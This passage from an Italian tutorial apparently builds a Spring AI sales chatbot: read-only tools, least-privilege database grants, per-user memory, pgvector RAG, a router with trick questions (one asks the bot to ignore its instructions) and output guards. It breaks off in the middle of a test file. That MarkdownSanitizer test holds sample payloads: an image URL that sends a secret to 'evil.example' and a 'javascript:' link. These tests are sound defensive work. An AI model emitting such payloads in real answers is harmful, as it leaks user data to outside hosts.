+<p>Limita il secondo scenario: la <strong>quota giornaliera atomica</strong> (20 domande per utente), la lunghezza massima della domanda e <em>una sola</em> riscrittura. Il budget vero si imposta anche nella console del provider (limite di spesa mensile): è il controllo che non dipende dal tuo codice.</p></details>
+</div>
+<div class="proj">
+<p class="proj-head">Progetto guida · tappa G2 · il punto unico verso il modello</p>
+<ol><li>Aggiungi lo starter <code>spring-ai-starter-model-openai</code> e le proprietà (chiave, base-url con <code>/v1</code>, modello, embedding).</li><li>Crea <code>ModelGateway</code> (testo, testo con memoria, struttura) che traduce ogni errore del provider in <code>AiUnavailableException</code> senza dettagli della richiesta.</li><li>Crea <code>Prompts.load</code> e i file in <code>resources/prompts/</code>.</li><li>Realizza le funzioni AI di base: 15 analisi dal database, 16 commento KPI (output strutturato), 17 classificazione recensioni, 18 report mensile.</li><li>Commit: <code>git commit -m "G2: ModelGateway, prompt e funzioni AI di base"</code>.</li></ol>
+<div class="checklist">
+<p class="box-title">Autoverifica</p>
+<ul><li>senza chiave: l'app parte, le voci 15–18 rispondono 503</li><li>con chiave: la voce 16 restituisce JSON valido</li><li>nessun log contiene la chiave (<code>grep -ri "sk-" logs/</code>)</li><li>i test usano un <code>ModelGateway</code> finto: nessuna chiamata di rete</li></ul>
+</div>
+</div>
+<h2 id="g3">G3 · Strumenti con @Tool</h2>
+<div class="ex" id="es7">
+<p class="ex-head"><span class="lvl base">Base</span> Esercizio 7 · Il tuo primo strumento</p>
+<p><strong>A cosa serve.</strong> Capire che il modello chiede, il programma esegue.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Scrivi <code>list_stores()</code> con <code>@Tool</code> e una descrizione che dica <em>quando</em> chiamarlo. Collegalo a un <code>ChatClient</code> con <code>.tools(new SalesTools(...))</code> e chiedi «che negozi ho?».</p>
+<p class="code-title">SalesTools.java · list_stores</p>
+<div class="hl"><pre><span></span><span class="nd">@Tool</span><span class="p">(</span><span class="n">description</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"Elenca i negozi della catena con il loro codice (store_id) e la città. Chiamala quando conosci solo la città."</span><span class="p">)</span>
+<span class="kd">public</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="nf">list_stores</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">evidence</span><span class="p">.</span><span class="na">call</span><span class="p">();</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">readOnly</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"SELECT DISTINCT store_id, city FROM v_sales_enriched ORDER BY store_id"</span><span class="p">)</span>
+<span class="w">            </span><span class="p">.</span><span class="na">query</span><span class="p">((</span><span class="n">rs</span><span class="p">,</span><span class="w"> </span><span class="n">n</span><span class="p">)</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="n">rs</span><span class="p">.</span><span class="na">getString</span><span class="p">(</span><span class="s">"store_id"</span><span class="p">)</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">" = "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">rs</span><span class="p">.</span><span class="na">getString</span><span class="p">(</span><span class="s">"city"</span><span class="p">))</span>
+<span class="w">            </span><span class="p">.</span><span class="na">list</span><span class="p">().</span><span class="na">stream</span><span class="p">().</span><span class="na">collect</span><span class="p">(</span><span class="n">Collectors</span><span class="p">.</span><span class="na">joining</span><span class="p">(</span><span class="s">"\n"</span><span class="p">));</span>
+<span class="p">}</span>
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Nel log degli strumenti compare una chiamata a <code>list_stores</code> e la risposta riporta i 5 negozi.</p><p><strong>Il codice, in breve.</strong></p>
+<p>La descrizione è l'unico testo che il modello legge per decidere: scrivila come istruzione a un collega.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Prova a cambiare la descrizione in «negozi» e osserva se il modello lo chiama meno spesso: è il modo per capire quanto pesa.</p></details>
+</div>
+<div class="ex" id="es8">
+<p class="ex-head"><span class="lvl intermedio">Intermedio</span> Esercizio 8 · Argomenti non fidati</p>
+<p><strong>A cosa serve.</strong> Validare ciò che il modello passa.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Per <code>monthly_revenue(storeId, month)</code> gestisci: codice negozio inesistente, mese <code>2026-13</code>, mese senza dati. Ogni caso restituisce un testo che <strong>dice che cosa fare</strong> e non lancia eccezioni.</p>
+<p class="code-title">SalesTools.java · monthly_revenue</p>
+<div class="hl"><pre><span></span><span class="nd">@Tool</span><span class="p">(</span><span class="n">description</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"Fatturato di un negozio in un mese, con la variazione percentuale sul mese precedente (se esiste)."</span><span class="p">)</span>
+<span class="kd">public</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="nf">monthly_revenue</span><span class="p">(</span><span class="nd">@ToolParam</span><span class="p">(</span><span class="n">description</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"codice del negozio, per esempio S1"</span><span class="p">)</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">storeId</span><span class="p">,</span>
+<span class="w">                              </span><span class="nd">@ToolParam</span><span class="p">(</span><span class="n">description</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"mese nel formato AAAA-MM, per esempio 2026-11"</span><span class="p">)</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">month</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">evidence</span><span class="p">.</span><span class="na">call</span><span class="p">();</span>
+<span class="w">    </span><span class="n">YearMonth</span><span class="w"> </span><span class="n">ym</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">parse</span><span class="p">(</span><span class="n">month</span><span class="p">);</span>
+<span class="w">    </span><span class="n">List</span><span class="o">&lt;</span><span class="n">MonthOverMonth</span><span class="o">&gt;</span><span class="w"> </span><span class="n">rows</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">analytics</span><span class="p">.</span><span class="na">monthOverMonth</span><span class="p">().</span><span class="na">stream</span><span class="p">()</span>
+<span class="w">            </span><span class="p">.</span><span class="na">filter</span><span class="p">(</span><span class="n">m</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="n">m</span><span class="p">.</span><span class="na">storeId</span><span class="p">().</span><span class="na">equalsIgnoreCase</span><span class="p">(</span><span class="n">storeId</span><span class="p">)</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">YearMonth</span><span class="p">.</span><span class="na">from</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">month</span><span class="p">()).</span><span class="na">equals</span><span class="p">(</span><span class="n">ym</span><span class="p">)).</span><span class="na">toList</span><span class="p">();</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">rows</span><span class="p">.</span><span class="na">isEmpty</span><span class="p">())</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="s">"ERRORE: nessun dato per il negozio "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">storeId</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">" nel mese "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">ym</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">". Controlla il codice con list_stores."</span><span class="p">;</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="n">MonthOverMonth</span><span class="w"> </span><span class="n">m</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">rows</span><span class="p">.</span><span class="na">getFirst</span><span class="p">();</span>
+<span class="w">    </span><span class="n">evidence</span><span class="p">.</span><span class="na">number</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">revenue</span><span class="p">());</span>
+<span class="w">    </span><span class="n">evidence</span><span class="p">.</span><span class="na">number</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">rank</span><span class="p">());</span>
+<span class="w">    </span><span class="n">StringBuilder</span><span class="w"> </span><span class="n">sb</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">StringBuilder</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">storeId</span><span class="p">()</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">" "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">ym</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">": fatturato "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">euro</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">revenue</span><span class="p">())</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">", posizione "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">m</span><span class="p">.</span><span class="na">rank</span><span class="p">()</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">" su 5"</span><span class="p">);</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">hasChange</span><span class="p">())</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">evidence</span><span class="p">.</span><span class="na">percentage</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">changePct</span><span class="p">());</span>
+<span class="w">        </span><span class="n">sb</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">", variazione sul mese precedente "</span><span class="p">).</span><span class="na">append</span><span class="p">(</span><span class="n">String</span><span class="p">.</span><span class="na">format</span><span class="p">(</span><span class="n">Locale</span><span class="p">.</span><span class="na">ITALY</span><span class="p">,</span><span class="w"> </span><span class="s">"%+.2f%%"</span><span class="p">,</span><span class="w"> </span><span class="n">m</span><span class="p">.</span><span class="na">changePct</span><span class="p">()));</span>
+<span class="w">    </span><span class="p">}</span><span class="w"> </span><span class="k">else</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">sb</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">", nessun mese precedente per il confronto"</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">sb</span><span class="p">.</span><span class="na">toString</span><span class="p">();</span>
+<span class="p">}</span>
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Tre input sbagliati → tre messaggi diversi e leggibili.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Il modello può correggersi se l'errore è chiaro («controlla il codice con list_stores»).</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Aggiungi un test unitario per ciascun caso. Un'eccezione non gestita viene rimandata al modello come messaggio tecnico oppure interrompe la richiesta: nessuna delle due è un buon comportamento.</p></details>
+</div>
+<div class="ex" id="es9">
+<p class="ex-head"><span class="lvl avanzato">Avanzato</span> Esercizio 9 · Dimostrare che gli strumenti non possono scrivere</p>
+<p><strong>A cosa serve.</strong> Trasformare un'intenzione («è di sola lettura») in una prova.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Scrivi un test che apre le connessioni di <code>agent_ro</code> e prova <code>INSERT</code>, <code>UPDATE</code>, <code>DELETE</code>, <code>DROP</code> e una <code>SELECT</code> su <code>app_user</code>. Ogni tentativo deve fallire con «permission denied». Aggiungi un controllo che elenca le tabelle esistenti e fallisce se ne compare una nuova leggibile da <code>agent_ro</code>.</p>
+<p class="code-title">V5__agent_readonly.sql (permessi)</p>
+<div class="hl"><pre><span></span><span class="k">GRANT</span><span class="w"> </span><span class="k">USAGE</span><span class="w"> </span><span class="k">ON</span><span class="w"> </span><span class="k">SCHEMA</span><span class="w"> </span><span class="k">public</span><span class="w"> </span><span class="k">TO</span><span class="w"> </span><span class="n">agent_ro</span><span class="p">;</span>
+<span class="k">GRANT</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="k">ON</span><span class="w"> </span><span class="n">v_sales_enriched</span><span class="w"> </span><span class="k">TO</span><span class="w"> </span><span class="n">agent_ro</span><span class="p">;</span>
+<span class="k">GRANT</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="k">ON</span><span class="w"> </span><span class="n">doc_chunks</span><span class="w"> </span><span class="k">TO</span><span class="w"> </span><span class="n">agent_ro</span><span class="p">;</span>
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Il test dà 10 tabelle illeggibili e 2 leggibili.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Il principio è il minimo privilegio: due <code>GRANT SELECT</code> e nient'altro.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Il secondo controllo (una tabella nuova non deve diventare leggibile per errore) intercetta un difetto reale: un <code>GRANT ... ON ALL TABLES</code> aggiunto in futuro allargherebbe in silenzio il perimetro del chatbot.</p></details>
+</div>
+<div class="proj">
+<p class="proj-head">Progetto guida · tappa G3 · strumenti di sola lettura</p>
+<ol><li>Crea la migrazione <code>V5</code> con il ruolo <code>agent_ro</code> (password dal segnaposto <code>${agentPassword}</code>) e solo due <code>GRANT SELECT</code>.</li><li>Crea il secondo <code>DataSource</code>, il <code>JdbcClient</code> e il repository di analisi in sola lettura.</li><li>Scrivi <code>SalesTools</code> (6 strumenti), <code>Evidence</code> e i test sugli argomenti.</li><li>Realizza la voce 19 (agente) senza memoria: solo strumenti di vendita.</li><li>Commit: <code>git commit -m "G3: strumenti @Tool e utente di sola lettura"</code>.</li></ol>
+<div class="checklist">
+<p class="box-title">Autoverifica</p>
+<ul><li><code>ReadOnlyDbIT</code> verde (3 test)</li><li>l'agente risponde «Monza Centro» sul fatturato più alto di novembre solo dopo aver chiamato lo strumento</li><li>domanda senza strumenti → risposta scartata con messaggio chiaro</li></ul>
+</div>
+</div>
+<h2 id="g4">G4 · Memoria</h2>
+<div class="ex" id="es10">
+<p class="ex-head"><span class="lvl base">Base</span> Esercizio 10 · Una conversazione che ricorda</p>
+<p><strong>A cosa serve.</strong> Vedere perché <code>CONVERSATION_ID</code> è obbligatorio.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Usa <code>MessageChatMemoryAdvisor</code> e chiedi «Quanto ha fatturato Desio?» e poi «E Arcore?». Poi togli l'identificativo di conversazione e osserva l'errore.</p>
+<p class="code-title">ModelGateway (estratto)</p>
+<div class="hl"><pre><span></span><span class="n">client</span><span class="p">.</span><span class="na">prompt</span><span class="p">().</span><span class="na">messages</span><span class="p">(</span><span class="n">messages</span><span class="p">)</span>
+<span class="w">    </span><span class="p">.</span><span class="na">advisors</span><span class="p">(</span><span class="n">MessageChatMemoryAdvisor</span><span class="p">.</span><span class="na">builder</span><span class="p">(</span><span class="n">memory</span><span class="p">).</span><span class="na">build</span><span class="p">())</span>
+<span class="w">    </span><span class="p">.</span><span class="na">advisors</span><span class="p">(</span><span class="n">a</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="n">a</span><span class="p">.</span><span class="na">param</span><span class="p">(</span><span class="n">ChatMemory</span><span class="p">.</span><span class="na">CONVERSATION_ID</span><span class="p">,</span><span class="w"> </span><span class="n">conversationId</span><span class="p">))</span>
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Con l'id: la seconda domanda è interpretata («Arcore» dopo «Desio»). Senza: <code>IllegalArgumentException</code>.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Il parametro è obbligatorio per tutti gli advisor di memoria; non esiste un id predefinito.</p>
+</div>
+<div class="ex" id="es11">
+<p class="ex-head"><span class="lvl intermedio">Intermedio</span> Esercizio 11 · Conversazioni con un proprietario</p>
+<p><strong>A cosa serve.</strong> Impedire che un utente legga la cronologia di un altro.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Aggiungi la tabella <code>chat_conversation (id, owner, mode)</code>. Un utente che usa l'id di una conversazione altrui deve ricevere <strong>404</strong>. Scrivi il test con due utenti.</p>
+<p><strong>Output atteso.</strong></p>
+<p>Alice crea la conversazione; Bob la chiede → 404 (non 403: non si rivela che esiste). Alice la riapre → 200.</p><p><strong>Il codice, in breve.</strong></p>
+<p>Il 404 è una scelta: con il 403 si confermerebbe l'esistenza dell'identificativo.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Cerca nel progetto <code>ChatServiceIT</code>: sono i test su proprietà, quota e modalità (assistente/agente).</p></details>
+</div>
+<div class="ex" id="es12">
+<p class="ex-head"><span class="lvl avanzato">Avanzato</span> Esercizio 12 · Che cosa entra nella memoria</p>
+<p><strong>A cosa serve.</strong> Evitare che un errore del modello si ripeta nei turni successivi.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Fai in modo che la risposta salvata in memoria sia <strong>quella già verificata</strong> (dopo i controlli sui numeri), non quella grezza del modello. Scrivi un test: una prima risposta con una cifra inventata viene riscritta; la memoria contiene solo la versione corretta.</p>
+<p class="code-title">ChatService.java · memoria dopo i controlli</p>
+<div class="hl"><pre><span></span><span class="w">    </span><span class="n">memory</span><span class="p">.</span><span class="na">clear</span><span class="p">(</span><span class="n">id</span><span class="p">);</span>
+<span class="w">    </span><span class="n">List</span><span class="o">&lt;</span><span class="n">Message</span><span class="o">&gt;</span><span class="w"> </span><span class="n">all</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">ArrayList</span><span class="o">&lt;&gt;</span><span class="p">(</span><span class="n">prior</span><span class="p">);</span>
+<span class="w">    </span><span class="n">all</span><span class="p">.</span><span class="na">add</span><span class="p">(</span><span class="k">new</span><span class="w"> </span><span class="n">UserMessage</span><span class="p">(</span><span class="n">question</span><span class="p">));</span>
+<span class="w">    </span><span class="n">all</span><span class="p">.</span><span class="na">add</span><span class="p">(</span><span class="k">new</span><span class="w"> </span><span class="n">AssistantMessage</span><span class="p">(</span><span class="n">answer</span><span class="p">));</span>
+<span class="w">    </span><span class="n">memory</span><span class="p">.</span><span class="na">add</span><span class="p">(</span><span class="n">id</span><span class="p">,</span><span class="w"> </span><span class="n">all</span><span class="p">);</span>
+<span class="p">}</span><span class="w"> </span><span class="k">else</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">memory</span><span class="p">.</span><span class="na">add</span><span class="p">(</span><span class="n">id</span><span class="p">,</span><span class="w"> </span><span class="n">List</span><span class="p">.</span><span class="na">of</span><span class="p">(</span><span class="k">new</span><span class="w"> </span><span class="n">UserMessage</span><span class="p">(</span><span class="n">question</span><span class="p">),</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">AssistantMessage</span><span class="p">(</span><span class="n">answer</span><span class="p">)));</span>
+<span class="p">}</span>
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Dopo la riscrittura, <code>memory.get(id)</code> ha la risposta corretta come ultimo messaggio.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Il vantaggio è la pulizia della cronologia; il costo è una scrittura in più.</p>
+</div>
+<div class="proj">
+<p class="proj-head">Progetto guida · tappa G4 · memoria e conversazioni</p>
+<ol><li>Aggiungi lo starter JDBC della memoria e la migrazione per <code>chat_conversation</code> e <code>agent_memory</code>.</li><li>Realizza <code>chat_conversation</code> con proprietario e modalità; 404 per id altrui.</li><li>Aggiungi alla voce 19 la memoria breve (advisor) e la lunga (<code>remember</code>/<code>recall</code>, per utente, con scadenza); endpoint per leggere e cancellare.</li><li>Commit: <code>git commit -m "G4: memoria breve e lunga con proprietario"</code>.</li></ol>
+<div class="checklist">
+<p class="box-title">Autoverifica</p>
+<ul><li><code>ChatServiceIT</code> verde</li><li>id altrui → 404</li><li>la memoria lunga di <code>mario</code> non è visibile da <code>admin</code></li><li>cancellare la memoria la rimuove davvero (verifica con una <code>SELECT</code> come proprietario)</li></ul>
+</div>
+</div>
+<h2 id="g5">G5 · RAG con pgvector</h2>
+<div class="ex" id="es13">
+<p class="ex-head"><span class="lvl base">Base</span> Esercizio 13 · Spezzare un documento</p>
+<p><strong>A cosa serve.</strong> Capire come cambiano i frammenti al variare di dimensione e sovrapposizione.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Prendi <code>knowledge/company/resi.md</code> e dividilo con il <code>Chunker</code> in tre configurazioni (300, 600, 1000 caratteri). Per ciascuna conta i frammenti e leggi quelli prodotti: una regola finisce spezzata a metà?</p>
+<p><strong>Output atteso.</strong></p>
+<p>La tabella dei risultati è tua: annota quanti frammenti escono e quale dimensione tiene intere le regole (nel progetto il valore adottato è nella classe <code>DocIndexer</code>).</p><details class="sol"><summary>Soluzione e commento</summary>
+<p>Regola pratica: un frammento = un'idea. Se una procedura in 4 passi viene tagliata in due frammenti, il modello ne vede metà.</p></details>
+</div>
+<div class="ex" id="es14">
+<p class="ex-head"><span class="lvl intermedio">Intermedio</span> Esercizio 14 · Indicizzazione idempotente</p>
+<p><strong>A cosa serve.</strong> Poter rilanciare l'indicizzazione senza duplicati.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Genera l'id di ogni frammento con <code>UUID.nameUUIDFromBytes((nomeFile + "#" + indice).getBytes(UTF_8))</code>. Lancia l'indicizzazione due volte e conta le righe di <code>doc_chunks</code>.</p>
+<p class="code-title">Verifica (psql)</p>
+<div class="hl"><pre><span></span><span class="k">SELECT</span><span class="w"> </span><span class="k">count</span><span class="p">(</span><span class="o">*</span><span class="p">)</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">doc_chunks</span><span class="p">;</span><span class="w">   </span><span class="c1">-- uguale dopo la prima e la seconda esecuzione</span>
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Il conteggio non cambia alla seconda esecuzione.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Con id casuali la seconda esecuzione raddoppierebbe i frammenti e la ricerca restituirebbe duplicati.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Se modifichi un documento e ottieni <em>meno</em> frammenti di prima, i vecchi non devono restare: il progetto cancella i frammenti dei file riletti prima di reinserirli (<code>DELETE ... WHERE metadata ->> 'source' IN (...)</code>). Scrivi il test: accorcia un file e controlla il conteggio.</p></details>
+</div>
+<div class="ex" id="es15">
+<p class="ex-head"><span class="lvl avanzato">Avanzato</span> Esercizio 15 · Tarare la soglia di somiglianza</p>
+<p><strong>A cosa serve.</strong> Trovare un valore di <code>RAG_MIN_SCORE</code> giustificato da misure, non da una sensazione.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Prepara 10 domande con risposta nei documenti e 10 fuori (meteo, cucina...). Per ciascuna stampa il punteggio del miglior frammento. Scegli la soglia che separa i due gruppi e calcola quante domande sbagliano.</p>
+<p><strong>Output atteso.</strong></p>
+<p>Tabella a due colonne (domanda, punteggio migliore) e una soglia con la motivazione. Con il server simulato i punteggi <strong>non sono significativi</strong>: l'esercizio ha senso solo con gli embedding reali.</p><details class="sol"><summary>Soluzione e commento</summary>
+<p>Con pochi esempi la soglia è fragile: scrivi nel report quanti esempi hai usato e quanti errori restano. Rivedila quando aggiungi documenti.</p></details>
+</div>
+<div class="proj">
+<p class="proj-head">Progetto guida · tappa G5 · ricerca nei documenti</p>
+<ol><li>Aggiungi lo starter pgvector, la migrazione <code>V4</code> (<code>vector(1536)</code>, indice HNSW coseno) e i due <code>VectorStore</code> (scrittura e sola lettura).</li><li>Scrivi i documenti di prova in <code>knowledge/company/</code> (8 file) e l'indicizzazione per l'admin (voce 20), con id deterministici e filtro <code>ChunkScreen</code>.</li><li>Crea <code>DocTools.search_company_docs</code> con soglia e messaggio per l'indice vuoto.</li><li>Commit: <code>git commit -m "G5: RAG su pgvector"</code>.</li></ol>
+<div class="checklist">
+<p class="box-title">Autoverifica</p>
+<ul><li>l'indicizzazione ripetuta non cambia il numero di righe</li><li><code>agent_ro</code> legge <code>doc_chunks</code> ma non può scriverci</li><li>domanda fuori tema → «Nessun documento pertinente»</li><li>una citazione <code>[resi.md]</code> compare solo se il file è stato letto</li></ul>
+</div>
+</div>
+<h2 id="g6">G6 · Il chatbot con confini</h2>
+<div class="ex" id="es16">
+<p class="ex-head"><span class="lvl base">Base</span> Esercizio 16 · Il router a mano</p>
+<p><strong>A cosa serve.</strong> Capire il comportamento prima di delegarlo al modello.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Scrivi su carta la rotta di 12 domande (DATA, POLICY, BOTH, OUT_OF_SCOPE) incluse quattro tranelli: una richiesta di ignorare le istruzioni, una domanda sul meteo di Monza, «e a Desio?» dopo una domanda sul fatturato, una domanda che mischia numeri e regole.</p>
+<p><strong>Output atteso.</strong></p>
+<p>Confronta con il file <code>prompts/router.txt</code>: gli esempi del prompt sono la tua tabella di verità.</p><details class="sol"><summary>Soluzione e commento</summary>
+<p>Le domande di approfondimento («e a Desio?») ereditano la rotta della precedente: per questo il router riceve anche l'ultima domanda.</p></details>
+</div>
+<div class="ex" id="es17">
+<p class="ex-head"><span class="lvl intermedio">Intermedio</span> Esercizio 17 · Quota giornaliera senza corse</p>
+<p><strong>A cosa serve.</strong> Far rispettare il limite di 20 domande anche con richieste simultanee.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Implementa il consumo con un'unica istruzione SQL che incrementa solo se <code>used &lt; limite</code>. Scrivi un test che lancia 30 richieste in parallelo e verifica che ne passino esattamente 20.</p>
+<p class="code-title">UsageLimiter.java · soluzione</p>
+<div class="hl"><pre><span></span><span class="n">Integer</span><span class="w"> </span><span class="n">used</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">jdbc</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"""</span>
+<span class="s">                INSERT INTO usage_counter (username, bucket, usage_day, used) VALUES (:u, :b, :d, 1)</span>
+<span class="s">                ON CONFLICT (username, bucket, usage_day)</span>
+<span class="s">                DO UPDATE SET used = usage_counter.used + 1 WHERE usage_counter.used &lt; :limit</span>
+<span class="s">                RETURNING used"""</span><span class="p">)</span>
+<span class="w">        </span><span class="p">.</span><span class="na">param</span><span class="p">(</span><span class="s">"u"</span><span class="p">,</span><span class="w"> </span><span class="n">username</span><span class="p">).</span><span class="na">param</span><span class="p">(</span><span class="s">"b"</span><span class="p">,</span><span class="w"> </span><span class="n">bucket</span><span class="p">).</span><span class="na">param</span><span class="p">(</span><span class="s">"d"</span><span class="p">,</span><span class="w"> </span><span class="n">day</span><span class="p">()).</span><span class="na">param</span><span class="p">(</span><span class="s">"limit"</span><span class="p">,</span><span class="w"> </span><span class="n">limit</span><span class="p">)</span>
+<span class="w">        </span><span class="p">.</span><span class="na">query</span><span class="p">(</span><span class="n">Integer</span><span class="p">.</span><span class="na">class</span><span class="p">).</span><span class="na">optional</span><span class="p">().</span><span class="na">orElse</span><span class="p">(</span><span class="kc">null</span><span class="p">);</span>
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>20 risposte positive, 10 con 429.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Controllo e incremento stanno nella stessa istruzione: nessuna finestra tra la lettura e la scrittura.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Aggiungi anche il <strong>rimborso</strong> quando il provider fallisce, con il suo test: l'utente non perde una domanda per un errore del servizio.</p></details>
+</div>
+<div class="ex" id="es18">
+<p class="ex-head"><span class="lvl avanzato">Avanzato</span> Esercizio 18 · Controllo dei numeri e attacchi al Markdown</p>
+<p><strong>A cosa serve.</strong> Verificare le due difese sull'output.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Scrivi test per <code>NumberGuard</code> (cifra non restituita dagli strumenti → segnalata; arrotondamento mostrato → accettata; separatori italiani) e per <code>MarkdownSanitizer</code> (immagine esterna, link <code>javascript:</code>, HTML, parentesi annidate).</p>
+<p class="code-title">MarkdownSanitizerTest.java · soluzione</p>
+<div class="hl"><pre><span></span><span class="kd">class</span> <span class="nc">MarkdownSanitizerTest</span><span class="w"> </span><span class="p">{</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">imagesAreRemovedKeepingTheAltText</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">assertThat</span><span class="p">(</span><span class="n">MarkdownSanitizer</span><span class="p">.</span><span class="na">clean</span><span class="p">(</span><span class="s">"Guarda ![grafico](https://evil.example/x.png?d=segreto) ora"</span><span class="p">)).</span><span class="na">isEqualTo</span><span class="p">(</span><span class="s">"Guarda grafico ora"</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">externalLinksBecomePlainText</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">assertThat</span><span class="p">(</span><span class="n">MarkdownSanitizer</span><span class="p">.</span><span class="na">clean</span><span class="p">(</span><span class="s">"Vai su [il sito](https://evil.example/p) subito"</span><span class="p">)).</span><span class="na">isEqualTo</span><span class="p">(</span><span class="s">"Vai su il sito subito"</span><span class="p">);</span>
+<span class="w">        </span><span class="n">assertThat</span><span class="p">(</span><span class="n">MarkdownSanitizer</span><span class="p">.</span><span class="na">clean</span><span class="p">(</span><span class="s">"[clic](javascript:alert(1))"</span><span class="p">)).</span><span class="na">isEqualTo</span><span class="p">(</span><span class="s">"clic"</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">bareUrlsAndAutolinksAreRemoved</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
